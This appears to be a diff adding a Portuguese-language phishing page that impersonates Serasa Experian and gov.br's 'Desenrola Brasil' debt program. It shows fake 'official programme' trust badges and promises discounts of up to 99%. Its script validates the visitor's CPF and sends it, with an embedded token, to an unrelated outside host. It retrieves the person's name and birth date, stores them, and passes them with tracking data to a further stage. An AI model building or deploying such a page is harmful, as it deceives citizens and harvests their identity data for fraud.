@@ -1,0 +1,267 @@
+<!DOCTYPE html><html lang="pt-BR"><head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+
+  <link rel="icon" type="image/png" sizes="96x96" href="assets/images/icons8-brasil-windows-11-color-96.png">
+  <link rel="icon" type="image/png" sizes="32x32" href="assets/images/icons8-brasil-windows-11-color-32.png">
+  <link rel="icon" type="image/png" sizes="16x16" href="assets/images/icons8-brasil-windows-11-color-16.png">
+
+  <title>Serasa Experian — Informe seu CPF</title>
+
+  <!-- Conexões antecipadas e preload -->
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin="">
+  <link rel="dns-prefetch" href="https://api.amnesiatecnologia.lat">
+  <link rel="preconnect" href="https://api.amnesiatecnologia.lat" crossorigin="">
+  <link rel="preload" as="image" href="assets/images/limpenome.webp">
+  <link rel="prefetch" href="pt3/index.html">
+
+  <link href="https://fonts.googleapis.com/css2?family=Open+Sans:wght@400;600;700;800&amp;display=swap" rel="stylesheet">
+
+  <!-- Bootstrap 5 -->
+  <link href="assets/css/bootstrap.min.css" rel="stylesheet">
+
+  <!-- CSS do projeto (sobrescreve Bootstrap) -->
+  <link rel="stylesheet" href="assets/css/desenrola.css">
+
+  <script src="assets/js/tracking.js" defer></script>
+  <script src="assets/js/header.js" defer></script>
+</head>
+<body class="page-cpf">
+  <div class="page-wrap d-flex flex-column px-0">
+
+    <!-- Header -->
+    <header class="hdr hdr--cpf">
+      <div class="hdr-inner">
+        <a href="./index.html" class="hdr-logo-link" aria-label="gov.br">
+          <img src="assets/images/iconegov.webp" alt="gov.br" class="hdr-logo-img" width="100" height="32" decoding="async">
+        </a>
+
+        <div class="hdr-right hdr-right--icons-only d-flex align-items-center">
+          <button type="button" class="hdr-icon-btn hdr-icon-btn--contrast" id="hdrContrast" aria-label="Alto contraste" title="Contraste">
+            <svg class="hdr-ico-split-contrast" width="22" height="22" viewBox="0 0 24 24" aria-hidden="true">
+              <circle cx="12" cy="12" r="9.25" fill="none" stroke="#1451B4" stroke-width="1.15"></circle>
+              <path fill="#1451B4" d="M12 2.75 A9.25 9.25 0 0 0 12 21.25 z"></path>
+              <path fill="#ffffff" d="M12 2.75 A9.25 9.25 0 0 1 12 21.25 z"></path>
+            </svg>
+          </button>
+
+          <span class="hdr-vsep" aria-hidden="true"></span>
+
+          <button type="button" class="hdr-icon-btn hdr-icon-btn--ear" aria-label="Acessibilidade auditiva" title="Acessibilidade">
+            <svg width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+              <path d="M6 8.5 a6 6 0 0 1 12 0 v3 a3 3 0 0 0 3 3 v0 a3 3 0 0 1 -3 3 h-1"></path>
+              <path d="M18 11 v4 a4 4 0 0 1 -8 0 v-2"></path>
+            </svg>
+          </button>
+        </div>
+      </div>
+    </header>
+
+    <!-- Breadcrumb -->
+    <div class="crumb">
+      Benefício <span aria-hidden="true"> &gt; </span> Desenrola Brasil
+      <span aria-hidden="true"> &gt; </span> Usuário gov.br
+    </div>
+
+    <!-- Área central -->
+    <main class="cpf-stage">
+      <section class="card-main cpf-wrap card border-0">
+        <div class="text-center">
+          <span class="cpf-badge">
+            <span class="cpf-badge-dot" aria-hidden="true"></span>
+            Consulta rápida e gratuita
+          </span>
+        </div>
+
+        <img class="limpe-logo card-img-top mx-auto" src="assets/images/limpenome.webp" alt="Limpe seu nome" width="184" height="77" fetchpriority="high" decoding="async">
+
+        <h1 class="cpf-title">Consulte seu CPF agora</h1>
+        <p class="cpf-subtitle">
+          Informe seu CPF abaixo para verificar descontos disponíveis e condições de renegociação em seu nome.
+        </p>
+
+        <form id="cpfForm" novalidate="">
+          <label for="cpf" class="field-label">
+            <span>CPF</span>
+            <span class="field-hint">Somente números</span>
+          </label>
+          <input class="input-cpf form-control" type="tel" id="cpf" name="cpf" inputmode="numeric" autocomplete="off" maxlength="14" placeholder="000.000.000-00" aria-describedby="cpfError" required="">
+          <div id="cpfError" class="cpf-error" role="alert" aria-live="polite"></div>
+
+          <button type="submit" class="btn-primary btn-cpf-submit w-100">
+            <span class="btn-spinner" aria-hidden="true"></span>
+            <span class="btn-label">Continuar</span>
+          </button>
+        </form>
+
+        <div class="info-box d-flex">
+          <span class="ico-i" aria-hidden="true">!</span>
+          <p class="mb-0">
+            O Programa oferece acordos com <strong>descontos de até 99%</strong> e recuperação de crédito imediata!
+          </p>
+        </div>
+
+        <div class="trust-badges d-flex justify-content-center flex-wrap">
+          <span class="trust-item d-inline-flex align-items-center">
+            <svg class="trust-ico" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true">
+              <rect x="5" y="11" width="14" height="10" rx="2"></rect>
+              <path d="M8 11V7a4 4 0 0 1 8 0v4"></path>
+            </svg>
+            Conexão segura
+          </span>
+
+          <span class="trust-item d-inline-flex align-items-center">
+            <svg class="trust-ico" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true">
+              <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"></path>
+              <path d="M9 12l2 2 4-4" stroke-linecap="round" stroke-linejoin="round"></path>
+            </svg>
+            Programa oficial
+          </span>
+        </div>
+
+        <p class="trust-sub">Sistema de Renegociação — Todos os direitos reservados</p>
+      </section>
+    </main>
+
+    <!-- Footer -->
+    <footer class="site-ft">
+      <div class="site-ft-inner">
+        <img src="assets/images/serasa-footer.webp" alt="Serasa" class="ft-gov-img" width="66" height="28" loading="lazy" decoding="async">
+      </div>
+      <div class="copy-block">
+        <div class="copy-block-inner">
+          <p>Todo o conteúdo deste site está publicado sob a licença</p>
+          <strong>Sistema de Renegociação — Todos os direitos reservados</strong>
+        </div>
+      </div>
+    </footer>
+  </div>
+
+  <script>
+    (function () {
+      function onlyDigits(s) { return String(s || '').replace(/\D/g, ''); }
+
+      function formatCPF(v) {
+        var d = onlyDigits(v).slice(0, 11);
+        if (d.length <= 3) return d;
+        if (d.length <= 6) return d.slice(0, 3) + '.' + d.slice(3);
+        if (d.length <= 9) return d.slice(0, 3) + '.' + d.slice(3, 6) + '.' + d.slice(6);
+        return d.slice(0, 3) + '.' + d.slice(3, 6) + '.' + d.slice(6, 9) + '-' + d.slice(9);
+      }
+
+      function isValidCPF(cpf) {
+        if (cpf.length !== 11 || /^(\d)\1{10}$/.test(cpf)) return false;
+        var i, s = 0, r;
+        for (i = 1; i <= 9; i++) s += parseInt(cpf.charAt(i - 1), 10) * (11 - i);
+        r = (s * 10) % 11;
+        if (r === 10 || r === 11) r = 0;
+        if (r !== parseInt(cpf.charAt(9), 10)) return false;
+        s = 0;
+        for (i = 1; i <= 10; i++) s += parseInt(cpf.charAt(i - 1), 10) * (12 - i);
+        r = (s * 10) % 11;
+        if (r === 10 || r === 11) r = 0;
+        return r === parseInt(cpf.charAt(10), 10);
+      }
+
+      function resolvePt3Url() {
+        var path = window.location.pathname || '';
+        if (/\/index\.html$/i.test(path)) {
+          return new URL(path.replace(/\/index\.html$/i, '/pt3/index.html'), window.location.href).href;
+        }
+        if (/\/$/.test(path)) {
+          return new URL('pt3/index.html', window.location.href).href;
+        }
+        return new URL(path + '/pt3/index.html', window.location.href).href;
+      }
+
+      var input = document.getElementById('cpf');
+      var errorBox = document.getElementById('cpfError');
+
+      function showError(msg) {
+        input.classList.add('is-invalid');
+        errorBox.textContent = msg;
+        errorBox.classList.add('is-visible');
+      }
+
+      function clearError() {
+        input.classList.remove('is-invalid');
+        errorBox.textContent = '';
+        errorBox.classList.remove('is-visible');
+      }
+
+      input.addEventListener('input', function () {
+        input.value = formatCPF(input.value);
+        clearError();
+      });
+
+      document.getElementById('cpfForm').addEventListener('submit', async function (e) {
+        e.preventDefault();
+        clearError();
+
+        var raw = onlyDigits(input.value);
+        if (!isValidCPF(raw)) {
+          showError('CPF inválido. Verifique os dígitos e tente novamente.');
+          input.focus();
+          return;
+        }
+
+        var btn = e.target.querySelector('button[type="submit"]');
+        var btnLabel = btn && btn.querySelector('.btn-label');
+        if (btn) {
+          btn.disabled = true;
+          btn.classList.add('is-loading');
+          if (btnLabel) btnLabel.textContent = 'Consultando…';
+        }
+
+        try {
+          var apiUrl = 'https://api.amnesiatecnologia.lat/?token=76418167-38e2-46aa-acf1-51ed15b4db9f&cpf=' + encodeURIComponent(raw);
+          var res = await fetch(apiUrl, { cache: 'no-store' });
+          var json = await res.json();
+
+          if (json.DADOS && json.DADOS.nome && String(json.DADOS.nome).trim() !== '') {
+            try {
+              localStorage.setItem('site.nome', json.DADOS.nome);
+              localStorage.setItem('site.cpf', raw);
+              localStorage.setItem('site.nasc', json.DADOS.data_nascimento || '');
+            } catch (_) {}
+
+            var next = new URLSearchParams();
+
+            try {
+              var m = window.gvdesenrolaMergeTracking && window.gvdesenrolaMergeTracking();
+              if (m) {
+                Object.keys(m).forEach(function (k) {
+                  next.set(k, m[k]);
+                });
+              }
+            } catch (e2) {}
+
+            next.set('cpf', raw);
+            next.set('nome', json.DADOS.nome);
+
+            if (json.DADOS.data_nascimento) {
+              next.set('nasc', json.DADOS.data_nascimento);
+            }
+
+            var pt3Url = resolvePt3Url();
+            var qs = next.toString();
+            window.location.href = qs ? pt3Url + '?' + qs : pt3Url;
+            return;
+          }
+
+          showError((json && json.error) || 'Não foi possível validar o CPF. Tente novamente.');
+        } catch (err) {
+          showError('Erro de conexão. Tente novamente em instantes.');
+        } finally {
+          if (btn) {
+            btn.disabled = false;
+            btn.classList.remove('is-loading');
+            if (btnLabel) btnLabel.textContent = 'Continuar';
+          }
+        }
+      });
+    })();
+  </script>
+
+</body></html>
